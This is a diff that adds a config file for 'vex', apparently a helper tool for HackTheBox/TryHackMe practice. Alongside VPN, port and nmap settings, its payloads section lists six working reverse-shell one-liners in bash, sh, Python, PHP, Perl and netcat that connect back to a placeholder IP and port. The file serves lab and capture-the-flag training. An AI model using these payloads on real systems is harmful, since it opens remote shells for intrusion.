@@ -1,0 +1,27 @@
+# vex config - edit freely. Everything uses {ip} and {port} placeholders.
+
+[net]
+# Your VPN interface. HTB/THM is usually tun0. Change if yours differs.
+interface = tun0
+
+[ports]
+listen = 4444
+serve = 8000
+
+[scan]
+# {ip} = target, {out} = path to the current room's nmap.md
+command = nmap -sC -sV -vv -p- -oN {out} {ip}
+
+[logging]
+# Session transcripts are OFF by default. Toggle per session with `log`
+# at the vex> prompt, or flip this to yes to default them on.
+sessions = no
+
+[payloads]
+# name = one-liner. Add your own; they show up in `vex payload`.
+bash    = bash -i >& /dev/tcp/{ip}/{port} 0>&1
+sh      = sh -i >& /dev/tcp/{ip}/{port} 0>&1
+python3 = python3 -c 'import socket,os,pty;s=socket.socket();s.connect(("{ip}",{port}));[os.dup2(s.fileno(),f)for f in(0,1,2)];pty.spawn("/bin/bash")'
+php     = php -r '$s=fsockopen("{ip}",{port});exec("/bin/sh -i <&3 >&3 2>&3");'
+perl    = perl -e 'use Socket;$i="{ip}";$p={port};socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));connect(S,sockaddr_in($p,inet_aton($i)));open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");'
+nc      = rm -f /tmp/f;mkfifo /tmp/f;cat /tmp/f|sh -i 2>&1|nc {ip} {port} >/tmp/f
